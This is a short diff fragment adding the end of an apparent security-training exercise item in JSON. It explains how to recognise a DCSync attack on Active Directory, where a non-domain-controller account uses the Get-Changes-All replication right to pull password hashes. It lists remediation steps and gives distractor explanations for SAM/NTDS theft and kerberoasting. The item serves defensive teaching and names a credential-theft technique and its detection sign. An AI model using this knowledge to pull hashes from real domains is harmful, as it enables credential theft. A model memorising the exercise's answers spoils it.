+   "lesson": "Only DCs should replicate. Get-Changes-All (1131f6ad...) from a non-DC = DCSync. Remove replication rights from non-DC accounts, reset the abused account and plan a double krbtgt reset.",
+   "topics": [
+    "T1003.006 DCSync",
+    "Active Directory"
+   ],
+   "near": {
+    "sam_ntds_theft": "No file was copied off a DC. The hashes were requested over the replication protocol.",
+    "kerberoasting": "That's probably how they got the password yesterday. What are they doing with it now?"
+   }
+  }
+ ]
+}
